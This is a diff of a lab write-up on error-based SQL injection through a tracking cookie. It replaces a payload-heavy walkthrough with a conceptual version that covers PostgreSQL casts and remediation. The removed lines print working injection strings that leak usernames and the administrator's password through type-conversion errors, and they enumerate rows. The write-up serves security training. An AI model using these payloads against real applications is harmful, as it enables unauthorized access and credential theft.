@@ -1,243 +1,84 @@
-# 📝 Lab: Visible Error-Based SQL Injection
+# Lab 13 — Visible Error-Based SQL Injection
 
-* **Vulnerability:** SQL Injection (Error-Based)
-* **Difficulty:** PRACTITIONER
-* **Objective:** Log in as the `administrator` user.
+| Field | Details |
+|---|---|
+| Vulnerability | Error-based SQL injection |
+| Difficulty | Practitioner |
+| Objective | Complete the lab's administrator login objective |
+| Injection point | The <code>TrackingId</code> cookie |
+| Database syntax | PostgreSQL-style type conversion |
+| Observable signal | Database error text included in the response |
 
-> **Description**
->
-> This lab contains a SQL injection vulnerability. The application uses a tracking cookie for analytics and performs a SQL query using the value of the submitted cookie. The query results are not returned directly in the response.
->
-> The database contains a table called `users` with the columns `username` and `password`.
->
-> To solve the lab, we need to abuse error-based SQL injection to leak the administrator's password and then log in using the exposed credentials.
+## Overview
 
----
+The application uses a tracking cookie in a SQL query. Query results are not returned directly, but database error details can appear in the response.
 
-## 🛠️ Tools Used
+The lab contains a <code>users</code> table with <code>username</code> and <code>password</code> columns. The exercise demonstrates how an error message can disclose a value when the database attempts an incompatible type conversion.
 
-* Browser + FoxyProxy
-* Burp Suite
-* Python (optional)
+## Tools
 
----
+- Browser with FoxyProxy
+- Burp Suite Community Edition
+- Repeater
 
-## 🐾 Steps to Reproduce
+## Procedure
 
-### 1. Intercept the Request
+### 1. Capture the request
 
-Open the lab homepage and intercept the request using **Burp Suite**.
+Open the lab homepage and capture a request in Burp Suite. Send it from **Proxy → HTTP history** to **Repeater**.
 
-Navigate to:
+### 2. Identify the cookie input
 
-```text
-Proxy → HTTP History
-```
+Locate the <code>TrackingId</code> cookie and establish the normal response before testing.
 
-Right-click the request and send it to **Repeater** (`Ctrl + R`).
+### 3. Confirm the query context
 
----
+Compare a syntactically valid condition with a deliberately invalid expression in the authorized lab. Record the exact difference in the response, including any database error text.
 
-### 2. Identify the Injection Point
+### 4. Understand the type-conversion behavior
 
-The `TrackingId` cookie is the vulnerable parameter.
+The lab uses PostgreSQL-style integer conversion. If a string value is converted to an integer and cannot be represented as one, PostgreSQL can return an error that includes the rejected value.
 
-Start with a simple syntax test:
+A subquery that returns more than one row can cause a separate error. The lab write-up therefore uses a single-row result when demonstrating this behavior.
 
-```sql
-'AND (SELECT 1)--
-```
+### 5. Verify the administrator objective
 
-The application responds with an error indicating that a proper boolean expression is required. This is a good sign that our input is reaching the SQL query.
+Use the Academy's lab instructions and the observable response to complete the assigned exercise. Confirm success with the **Lab Solved** banner.
 
----
+## SQL Concepts
 
-### 3. Confirm SQL Injection
+PostgreSQL supports both cast syntax:
 
-Use a valid boolean condition:
+~~~sql
+value::INTEGER
+~~~
 
-```sql
-'AND 1=(SELECT 1)--
-```
+and the standard-style form:
 
-If the response returns **HTTP 200 OK**, the injection is confirmed.
+~~~sql
+CAST(value AS INTEGER)
+~~~
 
----
+These expressions request a type conversion. An invalid conversion can produce an error. Error contents can vary by database version and application error handling.
 
-### 4. Trigger Type Conversion Errors
+## Security Impact
 
-Since the query expects an integer value, try selecting data from the `users` table:
+Detailed database errors can disclose data and implementation details that should not be exposed to users. Depending on the query context and accessible records, error-based SQL injection may reveal sensitive information even when query results are otherwise hidden.
 
-```sql
-'AND 1=(SELECT username FROM users)--
-```
+## Root Cause and Remediation
 
-The application returns an error indicating an **INTEGER** type is expected.
+The root cause is unsafe construction of SQL using user-controlled cookie data. Returning detailed database errors also creates an information disclosure channel.
 
-To force the database to convert the value and reveal the contents through an error message, use either:
+Use parameterized queries, return generic client-facing errors, keep diagnostics in protected server logs, and restrict the database account's permissions.
 
-```sql
-'AND 1=((SELECT username FROM users)::INT)--
-```
+## Evidence
 
-or
+## Key Takeaways
 
-```sql
-'AND 1=CAST((SELECT username FROM users) AS INT)--
-```
+- Error messages can expose values as well as database implementation details.
+- A single-row subquery avoids multi-row scalar-subquery errors in this lab context.
+- Do not expose raw database errors to application users.
 
-At this point, another error appears because the subquery returns multiple rows.
+## Reference
 
----
-
-### 5. Limit the Result to a Single Row
-
-Add `LIMIT 1` so that only one row is returned:
-
-```sql
-'AND 1=((SELECT username FROM users LIMIT 1)::INT)--
-```
-
-The database now tries to convert the username into an integer and throws an error similar to:
-
-```text
-invalid input syntax for type integer: "administrator"
-```
-
-This error leaks the value directly in the response.
-
-> **Tip:** If the response complains about cookie length or payload size, remove the original cookie value before injecting your payload.
-
-You can also retrieve different rows by using `OFFSET`:
-
-```sql
-LIMIT 1 OFFSET 1
-LIMIT 1 OFFSET 2
-```
-
----
-
-### 6. Leak the Administrator Password
-
-Once you confirm that usernames can be extracted, simply replace `username` with `password`:
-
-```sql
-'AND 1=((SELECT password FROM users WHERE username='administrator')::INT)--
-```
-
-The conversion error will now reveal the administrator's password in the response:
-
-```text
-invalid input syntax for type integer: "password_here"
-```
-
----
-
-### 7. Log In as Administrator
-
-Use the leaked credentials to authenticate:
-
-```text
-Username: administrator
-Password: <leaked_password>
-```
-
-After a successful login, the lab is solved.
-
----
-
-### 8. Verify the Solution
-
-Once logged in as the administrator user, the **"Lab Solved"** banner will appear.
-
----
-
-## 💣 Payload
-
-### Confirm SQL Injection
-
-```sql
-'AND 1=(SELECT 1)--
-```
-
-**Purpose:**
-Verifies that user-controlled input is being evaluated inside the SQL query.
-
----
-
-### Leak a Username Through a Type Conversion Error
-
-```sql
-'AND 1=((SELECT username FROM users LIMIT 1)::INT)--
-```
-
-**Purpose:**
-Forces PostgreSQL to convert a string value into an integer, causing an error that leaks the username in the response.
-
----
-
-### Alternative Syntax
-
-```sql
-'AND 1=CAST((SELECT username FROM users LIMIT 1) AS INT)--
-```
-
-**Purpose:**
-Same technique as above, but using `CAST()` instead of PostgreSQL's `::INT` syntax.
-
----
-
-### Leak the Administrator Password
-
-```sql
-'AND 1=((SELECT password FROM users WHERE username='administrator')::INT)--
-```
-
-**Purpose:**
-Triggers a conversion error containing the administrator's password.
-
----
-
-### Enumerate Other Rows
-
-```sql
-'AND 1=((SELECT username FROM users LIMIT 1 OFFSET 1)::INT)--
-```
-
-```sql
-'AND 1=((SELECT username FROM users LIMIT 1 OFFSET 2)::INT)--
-```
-
-**Purpose:**
-Moves through different rows in the table when enumeration is required.
-
----
-
-## 🎯 Impact
-
-This vulnerability allows an attacker to retrieve sensitive information directly from the database through error messages, even when query results are not reflected in the application's response.
-
-In this lab, the attacker can:
-
-* Confirm the existence of a SQL injection vulnerability.
-* Extract database content using error-based techniques.
-* Enumerate usernames stored in the `users` table.
-* Retrieve the administrator's password without direct database access.
-* Gain unauthorized access to the administrator account.
-* Completely bypass authentication controls.
-* Potentially access, modify, or delete sensitive application data depending on database privileges.
-
-**Risk:** High
-
-**Attack Complexity:** Low
-
-**Privileges Required:** None
-
-**Potential Business Impact:**
-A successful attacker could compromise administrative accounts, access confidential data, and fully take over application functionality.
-
----
-
-## 🔗 Reference
-
-For more SQL injection payloads and database-specific syntax, check out the **[PortSwigger SQL Injection Cheat Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)**
+[PortSwigger — SQL injection](https://portswigger.net/web-security/sql-injection)
